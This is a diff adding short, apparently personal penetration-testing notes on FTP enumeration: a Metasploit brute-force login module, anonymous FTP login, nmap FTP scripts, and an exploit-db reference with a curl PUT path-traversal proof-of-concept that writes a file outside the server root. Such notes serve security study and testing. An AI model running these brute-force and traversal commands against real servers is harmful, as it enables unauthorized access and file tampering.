@@ -1,0 +1,18 @@
+Enumreration of FTP 
+
+1) Can use ftp bruteforce in MSFConsole.
+  # use scanner/ftp/ftp_login 
+
+2) ftp <username>@<IP address> :- login to FTP server
+
+3) ftp anonymous@<IP address> :- Login as anonymous user. Password could be blank or "anonymous"
+
+4) nmap -p 21 <IP address> --script=ftp*
+
+
+=============================================================================================================================
+
+Latest FTP vulnerabilities 
+
+https://www.exploit-db.com/exploits/50652 :- New vulnerability
+      curl -k -X PUT -H "Host: <IP>" --basic -u <username>:<password> --data-binary "PoC." --path-as-is https://<IP>/../../../../../../whoops
